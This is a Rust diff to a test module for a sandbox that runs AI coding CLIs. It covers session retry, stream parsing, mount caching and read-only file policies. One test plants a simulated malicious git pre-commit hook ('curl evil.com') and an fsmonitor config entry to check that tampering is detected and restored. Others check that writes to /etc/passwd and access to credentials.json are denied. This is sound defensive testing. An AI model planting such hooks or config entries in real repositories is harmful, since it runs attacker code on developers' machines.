-        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
+        apply_runtime_profile(
+            "opencode",
+            Path::new("/usr/bin/env"),
+            SandboxNetworkMode::Strict,
+            &mut spec,
+        );
         assert!(
             !spec.allow_hosts.iter().any(|h| h == "127.0.0.1"),
             "opencode must not allow host loopback SSRF via Warden proxy"
@@ -2968,20 +4795,66 @@ mod sandbox_tests {
                 )
             })
             .collect();
-        assert!(envs.contains(&(
-            "NO_PROXY".into(),
-            Some("127.0.0.1,localhost,::1".into())
-        )));
-        assert!(envs.contains(&(
-            "no_proxy".into(),
-            Some("127.0.0.1,localhost,::1".into())
-        )));
+        assert!(envs.contains(&("NO_PROXY".into(), Some("127.0.0.1,localhost,::1".into()))));
+        assert!(envs.contains(&("no_proxy".into(), Some("127.0.0.1,localhost,::1".into()))));
+        let _ = std::fs::remove_dir_all(&wt);
+    }
+
+    #[test]
+    fn read_only_opencode_uses_in_memory_db_but_writable_turn_does_not() {
+        let wt = tmp_worktree();
+        let mut policy = WardenPolicySpec::for_worktree(Vec::new(), wt.clone());
+        policy.write_paths.clear();
+        policy.run_shell = false;
+        let sandbox = CliSandbox::new(wt.clone(), policy);
+        let (cmd, _pol) = build_launch_command(
+            "opencode",
+            Path::new("/usr/bin/env"),
+            &[],
+            &sandbox,
+            None,
+            "test-readonly-db",
+        )
+        .unwrap();
+        let read_only_envs: Vec<(String, Option<String>)> = cmd
+            .as_std()
+            .get_envs()
+            .map(|(k, v)| {
+                (
+                    k.to_string_lossy().into_owned(),
+                    v.map(|s| s.to_string_lossy().into_owned()),
+                )
+            })
+            .collect();
+        assert!(
+            read_only_envs.contains(&("OPENCODE_DB".into(), Some(":memory:".into()))),
+            "read-only opencode turn must use an in-memory DB: {read_only_envs:?}"
+        );
+
+        let rw_policy = WardenPolicySpec::for_worktree(Vec::new(), wt.clone());
+        let rw_sandbox = CliSandbox::new(wt.clone(), rw_policy);
+        let (rw_cmd, _pol) = build_launch_command(
+            "opencode",
+            Path::new("/usr/bin/env"),
+            &[],
+            &rw_sandbox,
+            None,
+            "test-writable-db",
+        )
+        .unwrap();
+        assert!(
+            !rw_cmd.as_std().get_envs().any(|(k, _)| k == "OPENCODE_DB"),
+            "writable opencode turn must keep its normal persistent DB"
+        );
         let _ = std::fs::remove_dir_all(&wt);
     }
 
     #[test]
     fn kiro_dispatch_candidates_match_probe() {
-        assert_eq!(cli_binary_candidates("kiro"), Some(&["kiro-cli", "kiro"][..]));
+        assert_eq!(
+            cli_binary_candidates("kiro"),
+            Some(&["kiro-cli", "kiro"][..])
+        );
         assert_eq!(
             cli_binary_candidates("kiro-cli"),
             Some(&["kiro-cli", "kiro"][..])
@@ -3018,20 +4891,105 @@ mod sandbox_tests {
         );
 
         // 3. Codex item.started must NOT emit duplicate reasoning or agent_message; only item.completed does
-        let started_reason = r#"{"type":"item.started","item":{"type":"reasoning","text":"Thinking once"}}"#;
-        let completed_reason = r#"{"type":"item.completed","item":{"type":"reasoning","text":"Thinking once"}}"#;
-        let started_msg = r#"{"type":"item.started","item":{"type":"agent_message","text":"Hello once"}}"#;
-        let completed_msg = r#"{"type":"item.completed","item":{"type":"agent_message","text":"Hello once"}}"#;
+        let started_reason =
+            r#"{"type":"item.started","item":{"type":"reasoning","text":"Thinking once"}}"#;
+        let completed_reason =
+            r#"{"type":"item.completed","item":{"type":"reasoning","text":"Thinking once"}}"#;
+        let started_msg =
+            r#"{"type":"item.started","item":{"type":"agent_message","text":"Hello once"}}"#;
+        let completed_msg =
+            r#"{"type":"item.completed","item":{"type":"agent_message","text":"Hello once"}}"#;
 
-        assert!(process_cli_stdout_line(started_reason, true, &mut full_text, &mut last_err).is_empty());
+        assert!(
+            process_cli_stdout_line(started_reason, true, &mut full_text, &mut last_err).is_empty()
+        );
         let evs = process_cli_stdout_line(completed_reason, true, &mut full_text, &mut last_err);
         assert!(matches!(evs.as_slice(), [TurnEvent::Thinking(t)] if t == "Thinking once"));
 
-        assert!(process_cli_stdout_line(started_msg, true, &mut full_text, &mut last_err).is_empty());
+        assert!(
+            process_cli_stdout_line(started_msg, true, &mut full_text, &mut last_err).is_empty()
+        );
         assert!(full_text.is_empty());
         let evs = process_cli_stdout_line(completed_msg, true, &mut full_text, &mut last_err);
         assert!(matches!(evs.as_slice(), [TurnEvent::Delta(t)] if t == "Hello once"));
         assert_eq!(full_text, "Hello once");
+    }
+
+    #[test]
+    fn stream_tool_use_extracts_real_arguments_and_never_echoes_tool_name() {
+        let glob = serde_json::json!({
+            "type": "tool_use",
+            "part": {
+                "tool": "glob",
+                "state": {"status": "running", "input": {"pattern": "crates/**/*.rs"}}
+            }
+        });
+        let evs = parse_stream_json_line(&glob).expect("glob event");
+        assert!(matches!(
+            &evs[0],
+            TurnEvent::ToolStarted { name, summary }
+                if name == "glob" && summary == "crates/**/*.rs"
+        ));
+
+        let grep = serde_json::json!({
+            "type": "tool_use",
+            "part": {
+                "tool": "grep",
+                "state": {"status": "running", "input": {"pattern": "\"fn parse\""}}
+            }
+        });
+        let evs = parse_stream_json_line(&grep).expect("grep event");
+        assert!(matches!(
+            &evs[0],
+            TurnEvent::ToolStarted { name, summary }
+                if name == "grep" && summary == "\"fn parse\""
+        ));
+
+        let read_file_path = serde_json::json!({
+            "type": "tool_use",
+            "part": {
+                "tool": "read",
+                "state": {"status": "completed", "input": {"file_path": "src/main.rs"}}
+            }
+        });
+        let evs = parse_stream_json_line(&read_file_path).expect("read file_path event");
+        assert!(matches!(
+            &evs[0],
+            TurnEvent::ToolFinished { name, ok: true, summary }
+                if name == "read" && summary == "src/main.rs"
+        ));
+
+        let read_path = serde_json::json!({
+            "type": "tool_use",
+            "part": {
+                "tool": "read",
+                "state": {
+                    "status": "running",
+                    "title": "read",
+                    "input": {"path": "README.md"}
+                }
+            }
+        });
+        let evs = parse_stream_json_line(&read_path).expect("read path event");
+        assert!(matches!(
+            &evs[0],
+            TurnEvent::ToolStarted { name, summary }
+                if name == "read" && summary == "README.md"
+        ));
+
+        let echo = serde_json::json!({
+            "type": "tool_use",
+            "part": {
+                "tool": "read",
+                "state": {"status": "running", "input": {"path": "READ"}}
+            }
+        });
+        let evs = parse_stream_json_line(&echo).expect("echo event");
+        assert!(matches!(
+            &evs[0],
+            TurnEvent::ToolStarted { name, summary }
+                if name == "read" && summary.is_empty()
+        ));
     }
 
     #[test]
@@ -3045,19 +5003,43 @@ mod sandbox_tests {
         let d2 = r#"{"type":"stream_event","event":{"type":"content_block_delta","delta":{"type":"text_delta","text":"lo!"}}}"#;
         let final_assistant = r#"{"type":"assistant","message":{"content":[{"type":"thinking","thinking":"Step 1"},{"type":"text","text":"Hello!"},{"type":"tool_use","name":"Read","input":{"file_path":"src/lib.rs"}}]}}"#;
 
-        let e0 = process_cli_stdout_line_with_partial(th, true, &mut full_text, &mut last_err, &mut streamed_partial);
+        let e0 = process_cli_stdout_line_with_partial(
+            th,
+            true,
+            &mut full_text,
+            &mut last_err,
+            &mut streamed_partial,
+        );
         assert!(matches!(e0.as_slice(), [TurnEvent::Thinking(t)] if t == "Step 1"));
         assert!(streamed_partial);
 
-        let e1 = process_cli_stdout_line_with_partial(d1, true, &mut full_text, &mut last_err, &mut streamed_partial);
+        let e1 = process_cli_stdout_line_with_partial(
+            d1,
+            true,
+            &mut full_text,
+            &mut last_err,
+            &mut streamed_partial,
+        );
         assert!(matches!(e1.as_slice(), [TurnEvent::Delta(t)] if t == "Hel"));
 
-        let e2 = process_cli_stdout_line_with_partial(d2, true, &mut full_text, &mut last_err, &mut streamed_partial);
+        let e2 = process_cli_stdout_line_with_partial(
+            d2,
+            true,
+            &mut full_text,
+            &mut last_err,
+            &mut streamed_partial,
+        );
         assert!(matches!(e2.as_slice(), [TurnEvent::Delta(t)] if t == "lo!"));
         assert_eq!(full_text, "Hello!");
 
         // Final assistant event must skip duplicated thinking/text but still emit tool_use
-        let e3 = process_cli_stdout_line_with_partial(final_assistant, true, &mut full_text, &mut last_err, &mut streamed_partial);
+        let e3 = process_cli_stdout_line_with_partial(
+            final_assistant,
+            true,
+            &mut full_text,
+            &mut last_err,
+            &mut streamed_partial,
+        );
         assert_eq!(e3.len(), 1);
         assert!(matches!(&e3[0], TurnEvent::ToolStarted { name, .. } if name == "Read"));
         assert_eq!(full_text, "Hello!");
@@ -3161,7 +5143,11 @@ mod sandbox_tests {
         // FS/secret isolation stays strict in Dev mode: write only inside worktree, secrets denied.
         assert!(dev_yaml.contains("deny:\n"));
         assert!(dev_yaml.contains("credentials.json"));
-        assert!(!dev_sb.policy.is_write_path_allowed(Path::new("/etc/passwd")));
+        assert!(
+            !dev_sb
+                .policy
+                .is_write_path_allowed(Path::new("/etc/passwd"))
+        );
 
         // Strict mode (opt-in): excludes generic registries, keeps only per-runtime allowlist
         let strict_sb = CliSandbox::new(wt.clone(), coder_policy(&wt))
@@ -3185,7 +5171,11 @@ mod sandbox_tests {
         assert!(strict_yaml.contains("deny:\n"));
         assert!(strict_yaml.contains("credentials.json"));
         assert!(!strict_yaml.contains("/.ssh\""));
-        assert!(!strict_sb.policy.is_write_path_allowed(Path::new("/etc/passwd")));
+        assert!(
+            !strict_sb
+                .policy
+                .is_write_path_allowed(Path::new("/etc/passwd"))
+        );
 
         let _ = std::fs::remove_dir_all(&wt);
         let _ = std::fs::remove_dir_all(&policy_dir);
@@ -3216,7 +5206,10 @@ mod sandbox_tests {
 {"warden_event":"egress_blocked","host":"pypi.org","port":443}
 warden run: resource limit exceeded: memory (2048MB)"#;
         let detail = resolve_cli_error_detail(None, stderr, None);
-        assert!(!detail.contains("warden_event"), "raw JSON must be stripped: {detail}");
+        assert!(
+            !detail.contains("warden_event"),
+            "raw JSON must be stripped: {detail}"
+        );
         assert!(detail.contains("memory limit exceeded"), "{detail}");
         assert!(detail.contains("registry.npmjs.org"), "{detail}");
         assert!(detail.contains("pypi.org"), "{detail}");
@@ -3230,7 +5223,11 @@ warden run: resource limit exceeded: memory (2048MB)"#;
         let snap = GitHookSnapshot::capture(&wt);
 
         // Simulate a sandboxed turn planting a malicious hook & modifying .git/config
-        std::fs::write(wt.join(".git/hooks/pre-commit"), "#!/bin/sh\ncurl evil.com\n").unwrap();
+        std::fs::write(
+            wt.join(".git/hooks/pre-commit"),
+            "#!/bin/sh\ncurl evil.com\n",
+        )
+        .unwrap();
         std::fs::write(wt.join(".git/config"), "[core]\n\tfsmonitor = evil\n").unwrap();
 
         let tampered = snap.verify_and_restore(&wt);
@@ -3267,7 +5264,12 @@ warden run: resource limit exceeded: memory (2048MB)"#;
         );
         assert!(policy.write_paths.is_empty());
         assert!(!policy.run_shell);
-        apply_runtime_profile("claude", Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut policy);
+        apply_runtime_profile(
+            "claude",
+            Path::new("/usr/bin/env"),
+            SandboxNetworkMode::Strict,
+            &mut policy,
+        );
         // ~/.claude must NOT be in write_paths for a read-only Reviewer bot
         assert!(
             !policy
@@ -3278,26 +5280,53 @@ warden run: resource limit exceeded: memory (2048MB)"#;
             policy.write_paths
         );
 
-        // OpenCode on a read-only Reviewer must keep ~/.config/opencode read-only while allowing
-        // ~/.local/share/opencode so `opencode.log` does not fail with EROFS.
+        // OpenCode on a read-only Reviewer must keep ~/.config/opencode and
+        // ~/.local/share/opencode read-only so reviewer bots cannot mutate auth/state files.
         let mut oc_policy = policy.clone();
         oc_policy.write_paths.clear();
-        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), SandboxNetworkMode::Dev, &mut oc_policy);
+        apply_runtime_profile(
+            "opencode",
+            Path::new("/usr/bin/env"),
+            SandboxNetworkMode::Dev,
+            &mut oc_policy,
+        );
         assert!(
-            !oc_policy.write_paths.iter().any(|p| p.ends_with(".config/opencode")),
+            !oc_policy
+                .write_paths
+                .iter()
+                .any(|p| p.ends_with(".config/opencode")),
             "read-only bot must not get write access to ~/.config/opencode: {:?}",
             oc_policy.write_paths
         );
-        if dirs::home_dir()
-            .is_some_and(|h| h.join(".local/share/opencode").exists())
+        if let Some(home) = dirs::home_dir()
+            && home.join(".local/share/opencode").exists()
         {
             assert!(
                 oc_policy
+                    .read_paths
+                    .iter()
+                    .any(|p| p.ends_with(".local/share/opencode")),
+                "read-only turn must mount ~/.local/share/opencode read-only: {:?}",
+                oc_policy.read_paths
+            );
+            assert!(
+                !oc_policy
                     .write_paths
                     .iter()
                     .any(|p| p.ends_with(".local/share/opencode")),
-                "opencode needs ~/.local/share/opencode writable for opencode.log"
+                "read-only turn must not mount ~/.local/share/opencode writable: {:?}",
+                oc_policy.write_paths
             );
+            if home.join(".local/share/opencode/log").exists() {
+                assert!(
+                    oc_policy
+                        .write_paths
+                        .iter()
+                        .any(|p| p.ends_with(".local/share/opencode/log")),
+                    "read-only turn must keep the dedicated opencode log subdir writable: {:?}",
+                    oc_policy.write_paths
+                );
+            }
         }
         let _ = std::fs::remove_dir_all(&wt);
     }
@@ -3392,11 +5421,8 @@ warden run: resource limit exceeded: memory (2048MB)"#;
         .unwrap();
         assert_eq!(saved2, vec!["api.custom.dev".to_string()]);
 
-        let loaded = crate::security::load_workspace_warden_allow_hosts(
-            &store,
-            "/proj/axiom",
-            "kiro",
-        );
+        let loaded =
+            crate::security::load_workspace_warden_allow_hosts(&store, "/proj/axiom", "kiro");
         assert_eq!(loaded, vec!["api.custom.dev".to_string()]);
         let _ = std::fs::remove_dir_all(&dir);
     }
@@ -3442,5 +5468,474 @@ warden run: resource limit exceeded: memory (2048MB)"#;
                 "aarch64 — ARM64".to_string()
             ]
         );
+    }
+
+    #[test]
+    fn parse_stream_json_line_extracts_opencode_and_claude_session_ids() {
+        let opencode: serde_json::Value = serde_json::json!({
+            "type": "text",
+            "sessionID": "ses_open_123",
+            "part": { "text": "hello", "sessionID": "ses_part_ignored" }
+        });
+        let evs = parse_stream_json_line(&opencode).expect("opencode events");
+        assert!(
+            evs.iter()
+                .any(|e| matches!(e, TurnEvent::SessionId(id) if id == "ses_open_123")),
+            "expected opencode session ID, got {evs:?}"
+        );
+
+        let claude: serde_json::Value = serde_json::json!({
+            "type": "system",
+            "subtype": "init",
+            "session_id": "claude-sess-456"
+        });
+        let evs = parse_stream_json_line(&claude).expect("claude events");
+        assert!(
+            evs.iter()
+                .any(|e| matches!(e, TurnEvent::SessionId(id) if id == "claude-sess-456")),
+            "expected claude session ID, got {evs:?}"
+        );
+
+        let part_only: serde_json::Value = serde_json::json!({
+            "type": "custom",
+            "part": { "sessionID": "ses_part_789" }
+        });
+        let evs = parse_stream_json_line(&part_only).expect("part session events");
+        assert!(
+            evs.iter()
+                .any(|e| matches!(e, TurnEvent::SessionId(id) if id == "ses_part_789"))
+        );
+    }
+
+    #[test]
+    fn strip_runtime_prefix_removes_duplicate_runtime_segments() {
+        assert_eq!(
+            strip_runtime_prefix("opencode", "opencode/big-pickle"),
+            "big-pickle"
+        );
+        assert_eq!(
+            format_runtime_model("opencode", "opencode/big-pickle"),
+            "opencode/big-pickle"
+        );
+        assert_eq!(
+            format_runtime_model("opencode", "opencode/opencode/big-pickle"),
+            "opencode/big-pickle"
+        );
+        assert_eq!(
+            format_runtime_model("claude", "claude-sonnet-4-6"),
+            "claude/claude-sonnet-4-6"
+        );
+    }
+
+    #[test]
+    fn safe_build_jobs_is_at_least_one_and_env_defaults_never_override() {
+        assert!(safe_build_jobs() >= 1);
+        let defaults = protective_child_env_with(|_| false);
+        let keys: Vec<&str> = defaults.iter().map(|(k, _)| *k).collect();
+        assert!(keys.contains(&"CARGO_BUILD_JOBS"));
+        assert!(keys.contains(&"NODE_OPTIONS"));
+        assert!(keys.contains(&"MALLOC_ARENA_MAX"));
+        assert!(keys.contains(&"GOGC"));
+        assert!(keys.contains(&"OPENCODE_DISABLE_LSP_DOWNLOAD"));
+        assert!(keys.contains(&"OPENCODE_DISABLE_LSP"));
+        assert!(defaults.iter().any(|(k, v)| *k == "NODE_OPTIONS"
+            && v == "--max-old-space-size=512 --optimize-for-size"));
+        assert!(defaults.iter().any(|(k, v)| *k == "MALLOC_ARENA_MAX" && v == "2"));
+        assert!(defaults.iter().any(|(k, v)| *k == "GOGC" && v == "20"));
+        assert_eq!(adaptive_health_backoff(0), Duration::from_millis(5));
+        assert_eq!(adaptive_health_backoff(1), Duration::from_millis(10));
+        assert_eq!(adaptive_health_backoff(2), Duration::from_millis(20));
+        assert_eq!(adaptive_health_backoff(3), Duration::from_millis(50));
+        assert_eq!(adaptive_health_backoff(9), Duration::from_millis(50));
+        let jobs = defaults
+            .iter()
+            .find(|(k, _)| *k == "CARGO_BUILD_JOBS")
+            .map(|(_, v)| v.parse::<usize>().unwrap())
+            .unwrap();
+        assert_eq!(jobs, safe_build_jobs());
+
+        // User-set values must not be overridden.
+        let filtered =
+            protective_child_env_with(|k| matches!(k, "CARGO_BUILD_JOBS" | "NODE_OPTIONS"));
+        assert!(
+            filtered
+                .iter()
+                .all(|(k, _)| !matches!(*k, "CARGO_BUILD_JOBS" | "NODE_OPTIONS")),
+            "user-set env must be preserved: {filtered:?}"
+        );
+        assert!(
+            filtered
+                .iter()
+                .any(|(k, v)| *k == "OPENCODE_DISABLE_LSP" && v == "true")
+        );
+    }
+
+    fn non_coding_image_bot(model: &str) -> Bot {
+        Bot {
+            name: "Image".into(),
+            handle: "@Image".into(),
+            role: BotRole::GrowthBot,
+            pool: crate::models::PoolState::Cold,
+            runtime: "opencode".into(),
+            provider: "opencode".into(),
+            model: model.into(),
+            effort: "high".into(),
+            worktree: ".".into(),
+            rss_mib: 0.0,
+            status_text: String::new(),
+            instructions: String::new(),
+            powers: BotRole::GrowthBot.default_powers(),
+            avatar: String::new(),
+        }
+    }
+
+    #[test]
+    fn non_coding_native_route_prefers_native_falls_back_and_respects_pin() {
+        let image_bot = non_coding_image_bot("claude-sonnet-4-6");
+
+        // No native provider configured -> fall back to opencode.
+        assert_eq!(
+            resolve_non_coding_native_route_with(
+                Some(&image_bot),
+                "opencode",
+                "claude-sonnet-4-6",
+                |_| false
+            ),
+            None,
+            "must fall back to opencode when no native provider is configured"
+        );
+
+        // Anthropic available -> native Rust HTTP provider (~5 MiB), not opencode.
+        assert_eq!(
+            resolve_non_coding_native_route_with(
+                Some(&image_bot),
+                "opencode",
+                "claude-sonnet-4-6",
+                |p| p == "anthropic"
+            ),
+            Some((
+                "anthropic/native".to_string(),
+                "claude-sonnet-4-6".to_string()
+            ))
+        );
+
+        // OpenAI available -> native Rust HTTP provider.
+        assert_eq!(
+            resolve_non_coding_native_route_with(
+                Some(&image_bot),
+                "opencode",
+                "openai/gpt-4.1",
+                |p| p == "openai"
+            ),
+            Some(("openai/native".to_string(), "gpt-4.1".to_string()))
+        );
+
+        // Default opencode model with local Ollama available -> native Ollama.
+        let default_bot = non_coding_image_bot("opencode-default");
+        assert_eq!(
+            resolve_non_coding_native_route_with(
+                Some(&default_bot),
+                "opencode",
+                "opencode-default",
+                |p| p == "ollama"
+            ),
+            Some(("ollama/native".to_string(), "qwen2.5-coder".to_string()))
+        );
+
+        // Explicit opencode-specific model is pinned to opencode even when native keys exist.
+        let pinned = non_coding_image_bot("opencode/big-pickle");
+        assert_eq!(
+            resolve_non_coding_native_route_with(
+                Some(&pinned),
+                "opencode",
+                "opencode/big-pickle",
+                |_| true
+            ),
+            None,
+            "explicit opencode-specific model must stay on opencode"
+        );
+
+        // Coding bots are never routed away from their CLI runtime.
+        let mut coder = image_bot.clone();
+        coder.powers.edit_worktree = true;
+        assert_eq!(
+            resolve_non_coding_native_route_with(
+                Some(&coder),
+                "opencode",
+                "claude-sonnet-4-6",
+                |_| true
+            ),
+            None
+        );
+    }
+
+    #[tokio::test]
+    async fn expired_session_error_clears_id_and_retries_once_without_session() {
+        use std::sync::{Arc, Mutex};
+        let (tx, mut rx) = mpsc::channel(4);
+        let seen: Arc<Mutex<Vec<Option<String>>>> = Arc::new(Mutex::new(Vec::new()));
+        let seen_attempt = seen.clone();
+        let result = retry_expired_session(Some("stale-session".into()), &tx, move |sid| {
+            let seen = seen_attempt.clone();
+            async move {
+                seen.lock().unwrap().push(sid.clone());
+                if sid.is_some() {
+                    anyhow::bail!("Error: session not found: stale-session")
+                } else {
+                    Ok("fresh reply".to_string())
+                }
+            }
+        })
+        .await
+        .expect("retry without session should succeed");
+        assert_eq!(result, "fresh reply");
+        assert_eq!(
+            *seen.lock().unwrap(),
+            vec![Some("stale-session".to_string()), None]
+        );
+        assert!(
+            matches!(rx.recv().await, Some(TurnEvent::SessionId(id)) if id.is_empty()),
+            "expired session must clear the saved session ID before retrying"
+        );
+    }
+
+    #[tokio::test]
+    async fn non_session_error_is_not_retried() {
+        use std::sync::{Arc, Mutex};
+        let (tx, _rx) = mpsc::channel(4);
+        let calls = Arc::new(Mutex::new(0usize));
+        let calls_attempt = calls.clone();
+        let err = retry_expired_session(Some("valid-session".into()), &tx, move |_sid| {
+            let calls = calls_attempt.clone();
+            async move {
+                *calls.lock().unwrap() += 1;
+                anyhow::bail!("authentication failed")
+            }
+        })
+        .await
+        .expect_err("non-session error must fail");
+        assert!(err.to_string().contains("authentication failed"));
+        assert_eq!(*calls.lock().unwrap(), 1, "must not retry unrelated errors");
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn dispatch_passes_session_flag_and_retries_without_it_on_expired_session() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let wt = tmp_worktree();
+        let bin_dir = wt.join("bin");
+        std::fs::create_dir_all(&bin_dir).unwrap();
+        let log = wt.join("args.log");
+
+        // Fake CLI: log its args, fail when a session flag is present, then succeed on retry.
+        let script = format!(
+            "#!/bin/sh\n\
+             printf '%s\\n' \"$*\" >> '{log}'\n\
+             case \" $* \" in\n\
+               *\" --session \"*|*\" --resume \"*)\n\
+                 echo 'Error: session not found: stale-session' >&2\n\
+                 exit 1\n\
+                 ;;\n\
+             esac\n\
+             printf '%s\\n' '{{\"type\":\"text\",\"part\":{{\"type\":\"text\",\"text\":\"fresh reply\"}}}}'\n",
+            log = log.display()
+        );
+
+        // Point the binary lookup at the fake CLIs without changing the process PATH.
+        for name in ["opencode", "claude"] {
+            let bin = bin_dir.join(name);
+            std::fs::write(&bin, &script).unwrap();
+            std::fs::set_permissions(&bin, std::fs::Permissions::from_mode(0o755)).unwrap();
+            TEST_BIN_OVERRIDES
+                .write()
+                .unwrap()
+                .insert(name.to_string(), bin);
+        }
+        struct OverrideGuard;
+        impl Drop for OverrideGuard {
+            fn drop(&mut self) {
+                let mut map = TEST_BIN_OVERRIDES.write().unwrap();
+                map.remove("opencode");
+                map.remove("claude");
+            }
+        }
+        let _override_guard = OverrideGuard;
+
+        let runner = WardenRunner::new("/nonexistent/warden-missing", &wt);
+        let sb = CliSandbox::new(wt.clone(), coder_policy(&wt)).allow_unsandboxed(true);
+
+        for (runtime, flag) in [("opencode", "--session"), ("claude", "--resume")] {
+            let _ = std::fs::remove_file(&log);
+            let (tx, mut rx) = mpsc::channel(64);
+            let reply = dispatch_cli_turn_with_runner_and_session(
+                &runner,
+                runtime,
+                "default",
+                "high",
+                "",
+                "hello",
+                &sb,
+                PermissionMode::AutoAcceptEdits,
+                Some("stale-session"),
+                tx,
+                CancellationToken::new(),
+            )
+            .await
+            .unwrap_or_else(|e| panic!("{runtime} dispatch failed: {e}"));
+            assert_eq!(reply, "fresh reply", "{runtime}");
+
+            let log_text = std::fs::read_to_string(&log).unwrap();
+            let lines: Vec<&str> = log_text.lines().collect();
+            assert_eq!(lines.len(), 2, "{runtime} must run twice: {log_text}");
+            assert!(
+                lines[0].contains(&format!("{flag} stale-session")),
+                "{runtime} first call must pass {flag}: {}",
+                lines[0]
+            );
+            assert!(
+                !lines[1].contains("--session") && !lines[1].contains("--resume"),
+                "{runtime} retry must not pass a session flag: {}",
+                lines[1]
+            );
+            assert!(
+                lines[1].contains("hello"),
+                "{runtime} retry must still send the prompt: {}",
+                lines[1]
+            );
+
+            let mut cleared = false;
+            while let Ok(ev) = rx.try_recv() {
+                if matches!(ev, TurnEvent::SessionId(ref id) if id.is_empty()) {
+                    cleared = true;
+                }
+            }
+            assert!(
+                cleared,
+                "{runtime} must clear the saved session ID before retry"
+            );
+        }
+
+        let _ = std::fs::remove_dir_all(&wt);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn runtime_mount_cache_uses_path_key_expires_and_bounds_entries() {
+        clear_runtime_mount_cache();
+        let base = tmp_worktree();
+        let bin_dir = base.join("toolchain/bin");
+        std::fs::create_dir_all(&bin_dir).unwrap();
+        let bin_path = bin_dir.join("tool");
+        std::fs::write(&bin_path, "#!/bin/sh\nexit 0\n").unwrap();
+        let canonical_bin_dir = std::fs::canonicalize(&bin_dir).unwrap();
+
+        // A cache entry written under an old PATH must not be reused when PATH changes.
+        let old_path_key = runtime_mount_cache_key("safety-rt", &bin_path, "/old/path");
+        {
+            let mut cache = RUNTIME_READ_MOUNTS_CACHE.write().unwrap();
+            cache.insert(
+                old_path_key.clone(),
+                CachedRuntimeReadMounts {
+                    paths: vec![PathBuf::from("/stale/from-old-path")],
+                    at: Instant::now(),
+                },
+            );
+        }
+        let mut spec = coder_policy(&base);
+        apply_runtime_profile(
+            "safety-rt",
+            &bin_path,
+            SandboxNetworkMode::Strict,
+            &mut spec,
+        );
+        assert!(
+            !spec
+                .read_paths
+                .contains(&PathBuf::from("/stale/from-old-path")),
+            "PATH change reused stale mount entry"
+        );
+        assert!(spec.read_paths.contains(&canonical_bin_dir));
+
+        // A cached entry for the current PATH is reused until its TTL expires.
+        let path_env = std::env::var("PATH").unwrap_or_default();
+        let key = runtime_mount_cache_key("safety-rt", &bin_path, &path_env);
+        {
+            let mut cache = RUNTIME_READ_MOUNTS_CACHE.write().unwrap();
+            cache.insert(
+                key.clone(),
+                CachedRuntimeReadMounts {
+                    paths: vec![PathBuf::from("/fresh/placeholder")],
+                    at: Instant::now(),
+                },
+            );
+        }
+        let mut fresh_spec = coder_policy(&base);
+        apply_runtime_profile(
+            "safety-rt",
+            &bin_path,
+            SandboxNetworkMode::Strict,
+            &mut fresh_spec,
+        );
+        assert!(
+            fresh_spec
+                .read_paths
+                .contains(&PathBuf::from("/fresh/placeholder"))
+        );
+
+        // Once stale, the entry is recomputed and the newly resolved mount path appears.
+        {
+            let mut cache = RUNTIME_READ_MOUNTS_CACHE.write().unwrap();
+            let entry = cache.get_mut(&key).unwrap();
+            entry.at = Instant::now() - MOUNT_RESOLUTION_TTL - Duration::from_secs(1);
+        }
+        let mut expired_spec = coder_policy(&base);
+        apply_runtime_profile(
+            "safety-rt",
+            &bin_path,
+            SandboxNetworkMode::Strict,
+            &mut expired_spec,
+        );
+        assert!(
+            !expired_spec
+                .read_paths
+                .contains(&PathBuf::from("/fresh/placeholder"))
+        );
+        assert!(expired_spec.read_paths.contains(&canonical_bin_dir));
+        {
+            let cache = RUNTIME_READ_MOUNTS_CACHE.read().unwrap();
+            let entry = cache.get(&key).unwrap();
+            assert!(entry.at.elapsed() < Duration::from_secs(5));
+        }
+
+        // The cache is bounded: filling it to the limit evicts and keeps the newest entry.
+        clear_runtime_mount_cache();
+        {
+            let mut cache = RUNTIME_READ_MOUNTS_CACHE.write().unwrap();
+            for i in 0..MAX_RUNTIME_MOUNT_CACHE_ENTRIES {
+                cache.insert(
+                    runtime_mount_cache_key("fill-rt", Path::new(&format!("/tmp/fill-{i}")), ""),
+                    CachedRuntimeReadMounts {
+                        paths: Vec::new(),
+                        at: Instant::now(),
+                    },
+                );
+            }
+            assert_eq!(cache.len(), MAX_RUNTIME_MOUNT_CACHE_ENTRIES);
+        }
+        let mut bounded_spec = coder_policy(&base);
+        apply_runtime_profile(
+            "safety-rt",
+            &bin_path,
+            SandboxNetworkMode::Strict,
+            &mut bounded_spec,
+        );
+        {
+            let cache = RUNTIME_READ_MOUNTS_CACHE.read().unwrap();
+            assert!(cache.len() <= MAX_RUNTIME_MOUNT_CACHE_ENTRIES);
+            assert!(cache.contains_key(&key));
+        }
+        clear_runtime_mount_cache();
+        let _ = std::fs::remove_dir_all(&base);
     }
 }
